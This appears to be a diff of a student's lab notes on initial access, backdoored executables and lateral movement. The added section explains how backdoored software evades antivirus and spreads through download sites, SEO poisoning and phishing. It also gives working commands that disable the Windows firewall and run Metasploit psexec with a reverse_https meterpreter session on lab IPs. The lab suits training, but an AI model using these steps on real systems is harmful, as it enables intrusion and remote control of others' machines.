@@ -1,5 +1,4 @@
 # Initial Access and Execution Lab 
---- 
 
 ### Prerequisite 
 
@@ -216,5 +215,44 @@ Still auto closes on me even after rolling back
 - Signature based sees that these are so similar to legitimate binary's that the anti virus software fails to detect them because it recognizes them as legitimate binary's 
 - For heuristic detection it gets confused due to the functionality of the binary and how legitimate it looks. 
 ### How could an attacker distribute a backdoored executable at scale?
-- 
+- Upload the backdoored application to a third party downloading site in order to have people download it under the impression it is legitimate
+- Use search engine optimization poisoning in order to manipulate the search rankings in order to have the backdoored version appear before of the real ones. 
+- Start a phishing campaign in order to have users download it under the context that they need to download it. 
 ### What is the risk of using unsigned or unverified software from third-party sources?
+- No integrity and or accountability, Also requires the user to verify the software is legitimate and not malicious. 
+
+# Task 3 Credential-Based Lateral Movement with PSExec 
+
+## Setup Registry Key and Firewall 
+We need to add the required registry key on window 10 VM so that PSExec then also disbale the firewall firewall.
+
+```
+REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+```
+```
+netsh advfirewall set allprofiles state off
+```
+## Set up PSExex in Metasploit 
+---
+On our Kali box 
+```
+use exploit/windows/smb/psexec
+set payload windows/x64/meterpreter/reverse_https
+set RHOST 10.0.17.56
+set SMBUSER champuser
+set SMBPASS [champuser's password]
+set LHOST 10.0.17.39
+set LPORT 8443
+show options
+exploit
+```
+- 8443 is common HTTPS alternate port 
+
+### Execute the module and verify the session 
+```
+run 
+getuid 
+```
+---
+
+# [Enumeration](url)
